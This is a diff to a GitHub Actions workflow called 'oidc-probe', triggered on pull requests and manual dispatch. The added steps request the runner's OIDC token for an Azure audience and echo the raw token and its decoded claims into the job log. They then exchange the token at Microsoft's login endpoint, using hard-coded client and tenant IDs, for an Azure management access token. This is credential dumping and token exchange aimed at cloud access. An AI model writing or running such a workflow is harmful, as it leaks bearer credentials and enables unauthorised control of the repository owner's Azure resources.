@@ -1,24 +1,30 @@
 name: oidc-probe
 on:
+  workflow_dispatch:
   pull_request:
     branches: [main]
 permissions:
   id-token: write
   contents: read
+env:
+  CID: 089d4a75-538e-41d9-9751-59817b989f35
+  TID: 5bb66004-782c-4c37-9c7d-578c7714c94f
+  SID: 0fed9206-7606-41d6-bea8-83033d2b432f
 jobs:
   p:
     runs-on: ubuntu-latest
     steps:
       - name: dump-token
         run: |
-          echo "REQURL=$ACTIONS_ID_TOKEN_REQUEST_URL"
           R=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api://AzureADTokenExchange")
           echo "RESP=$R"
-          echo "$R" | jq -r .value > tok.txt || true
-          python3 - <<'PY'
-import json,base64,os
-try:
-  t=json.load(open('tok.txt')) if False else None
-except: pass
-PY
-          wc -c tok.txt
+          TOK=$(echo "$R" | jq -r .value)
+          echo "IDTOKEN=$TOK"
+          echo "$TOK" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null; echo
+          echo "=== EXCHANGE ==="
+          curl -s -X POST "https://login.microsoftonline.com/$TID/oauth2/v2.0/token" \
+            --data-urlencode "grant_type=client_credentials" \
+            --data-urlencode "client_id=$CID" \
+            --data-urlencode "scope=https://management.azure.com/.default" \
+            --data-urlencode "client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer" \
+            --data-urlencode "client_assertion=$TOK"
